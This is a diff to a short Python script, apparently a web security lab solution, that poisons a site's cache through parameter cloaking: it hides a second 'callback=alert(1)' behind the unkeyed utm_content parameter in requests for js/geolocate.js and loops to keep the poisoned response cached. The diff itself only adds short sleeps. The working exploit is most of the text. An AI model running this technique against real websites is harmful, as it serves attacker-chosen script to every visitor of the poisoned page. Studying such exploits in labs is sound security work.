@@ -1,5 +1,6 @@
 import requests
 import argparse
+from time import sleep
 
 # Per vedere se funziona: aprire il sito da una nuova scheda di un nuovo browser dopo l'esecuzione dello script, facendo uscire l'alert()
 # IMPORTANTE: passare l'INTERO sito come parametro
@@ -37,6 +38,7 @@ print('Noticing that the "utm_content" parameter is excluded from the cache key'
 print("Doing a loop in order to update the cache Age (max-age=35)")
 for i in range(100):
     website = session.get(f"{args.website}js/geolocate.js?callback=setCountryCookie&utm_content=foo;callback=bar")
+    sleep(0.1)
 
 output(website)
 
@@ -44,5 +46,6 @@ print('Changing the "callback" function into an "alert(1)" ')
 print("Doing a loop in order to update the cache Age (max-age=35)")
 for i in range(100):
     website = session.get(f"{args.website}js/geolocate.js?callback=setCountryCookie&utm_content=foo;callback=alert(1)")
+    sleep(0.1)
 
 output(website)
